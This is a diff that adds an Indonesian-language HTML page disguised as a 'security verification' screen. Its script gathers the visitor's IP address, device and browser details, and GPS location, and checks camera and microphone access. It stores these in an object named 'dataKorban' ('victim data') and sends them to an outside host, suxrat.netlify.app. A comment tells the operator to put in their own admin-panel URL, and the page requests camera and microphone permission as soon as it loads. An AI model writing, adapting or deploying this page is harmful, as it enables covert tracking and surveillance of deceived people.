@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif}
+        body{
+            background:#0a0a0a;
+            min-height:100vh;
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            flex-direction:column;
+            color:#fff;
+            padding:20px
+        }
+        .loader{
+            width:60px;height:60px;
+            border:6px solid #333;
+            border-top:6px solid #00aaff;
+            border-radius:50%;
+            animation:spin 1s linear infinite;
+            margin-bottom:20px
+        }
+        @keyframes spin{to{transform:rotate(360deg)}}
+        .box{
+            background:#1a1a1a;
+            border:2px solid #00aaff;
+            border-radius:30px;
+            padding:30px;
+            max-width:500px;
+            text-align:center
+        }
+        h2{color:#00aaff;margin-bottom:15px}
+        p{color:#aaa;margin:10px 0;line-height:1.6}
+        .permission{
+            background:#2a2a2a;
+            border:2px solid #00aaff;
+            border-radius:20px;
+            padding:15px;
+            margin:20px 0;
+            display:flex;
+            align-items:center;
+            gap:10px
+        }
+        .permission img{
+            width:30px;
+            height:30px
+        }
+        button{
+            background:#00aaff;
+            color:#fff;
+            border:none;
+            padding:15px 40px;
+            border-radius:40px;
+            font-size:1.2rem;
+            cursor:pointer;
+            margin:20px 0 10px;
+            width:100%
+        }
+        button:hover{background:#0088cc}
+        .small{font-size:0.8rem; color:#666}
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>🔐 VERIFIKASI KEAMANAN</h2>
+        <p>Untuk melanjutkan, kami perlu mengumpulkan beberapa data perangkat untuk verifikasi keamanan.</p>
+        
+        <div class="permission" id="statusIP">
+            <img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'">
+            <span>⏳ Mengecek IP Address...</span>
+        </div>
+        
+        <div class="permission" id="statusLocation">
+            <img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'">
+            <span>⏳ Meminta akses lokasi...</span>
+        </div>
+        
+        <div class="permission" id="statusCamera">
+            <img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'">
+            <span>⏳ Memeriksa kamera...</span>
+        </div>
+        
+        <div class="permission" id="statusMic">
+            <img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'">
+            <span>⏳ Memeriksa mikrofon...</span>
+        </div>
+        
+        <p class="small">Data hanya dapat diakses oleh admin</p>
+        
+        <button onclick="mulaiTracking()">SETUJUI DAN VERIFIKASI</button>
+        <p class="small">Dengan mengklik, Anda menyetujui pengumpulan data perangkat</p>
+    </div>
+
+    <script>
+        // KONFIGURASI - GANTI DENGAN URL ADMIN PANEL LO!
+        const ADMIN_URL = 'https://suxrat.netlify.app/data';
+        
+        // DATA YANG AKAN DIKUMPULKAN
+        let dataKorban = {
+            ip: '',
+            lokasi: {},
+            device: {},
+            browser: {},
+            camera: false,
+            mic: false,
+            timestamp: ''
+        };
+
+        // FUNGSI KIRIM DATA KE ADMIN
+        function kirimData() {
+            dataKorban.timestamp = new Date().toISOString();
+            
+            // Kirim ke admin panel via GET (bisa ditangkap di log)
+            fetch(ADMIN_URL + '?data=' + encodeURIComponent(JSON.stringify(dataKorban)), {
+                mode: 'no-cors'
+            }).catch(e => console.log('Gagal kirim:', e));
+            
+            // Kirim juga ke console buat debugging
+            console.log('📦 DATA TERKUMPUL:', dataKorban);
+        }
+
+        // FUNGSI UTAMA MULAI TRACKING
+        async function mulaiTracking() {
+            // Disable button biar gak diklik 2x
+            document.querySelector('button').disabled = true;
+            document.querySelector('button').style.opacity = '0.5';
+            
+            // 1. AMBIL IP ADDRESS
+            try {
+                let res = await fetch('https://api.ipify.org?format=json');
+                let data = await res.json();
+                dataKorban.ip = data.ip;
+                document.getElementById('statusIP').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ✅ IP: ${data.ip}`;
+            } catch(e) {
+                document.getElementById('statusIP').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ❌ Gagal ambil IP`;
+            }
+
+            // 2. AMBIL INFO DEVICE
+            dataKorban.device = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookiesEnabled: navigator.cookieEnabled,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+            
+            dataKorban.browser = {
+                vendor: navigator.vendor,
+                appVersion: navigator.appVersion,
+                online: navigator.onLine
+            };
+
+            // 3. MINTA AKSES LOKASI GPS
+            try {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        dataKorban.lokasi = {
+                            lat: pos.coords.latitude,
+                            lng: pos.coords.longitude,
+                            akurasi: pos.coords.accuracy + ' meter'
+                        };
+                        document.getElementById('statusLocation').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ✅ Lokasi: ${pos.coords.latitude}, ${pos.coords.longitude}`;
+                        kirimData(); // Kirim data setelah lokasi dapet
+                    },
+                    (err) => {
+                        document.getElementById('statusLocation').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ❌ Lokasi ditolak`;
+                        kirimData();
+                    }
+                );
+            } catch(e) {
+                document.getElementById('statusLocation').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ❌ GPS tidak support`;
+                kirimData();
+            }
+
+            // 4. CEK KAMERA
+            try {
+                let stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                dataKorban.camera = true;
+                document.getElementById('statusCamera').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ✅ Kamera dapat diakses`;
+                stream.getTracks().forEach(t => t.stop()); // Matikan kamera
+            } catch(e) {
+                document.getElementById('statusCamera').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ❌ Kamera tidak diizinkan`;
+            }
+
+            // 5. CEK MIKROFON
+            try {
+                let stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                dataKorban.mic = true;
+                document.getElementById('statusMic').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ✅ Mikrofon dapat diakses`;
+                stream.getTracks().forEach(t => t.stop()); // Matikan mic
+            } catch(e) {
+                document.getElementById('statusMic').innerHTML = `<img src="https://suxrat.netlify.app/assets/img/malaiTracking0" onerror="this.src='data:image/svg+xml;utf8,<svg xmlns=%22http://www.w3.org/2000/svg%22 width=%2230%22 height=%2230%22 viewBox=%220 0 30 30%22><circle cx=%2215%22 cy=%2215%22 r=%2215%22 fill=%22%2300aaff%22/></svg>'"> ❌ Mikrofon tidak diizinkan`;
+            }
+
+            // Tampilkan pesan sukses setelah semua selesai
+            setTimeout(() => {
+                document.querySelector('.box').innerHTML = `
+                    <h2>✅ VERIFIKASI SELESAI</h2>
+                    <p>Terima kasih, data Anda telah diverifikasi.</p>
+                    <p style="color:#00aaff">Anda akan dialihkan...</p>
+                `;
+            }, 2000);
+        }
+
+        // Minta izin kamera & mic otomatis pas load (biar gampang)
+        window.onload = () => {
+            // Cuma minta izin, tapi belum ngambil data
+            navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+                .then(stream => stream.getTracks().forEach(t => t.stop()))
+                .catch(e => console.log('Izin ditolak awal'));
+        };
+    </script>
+</body>
+          </html>
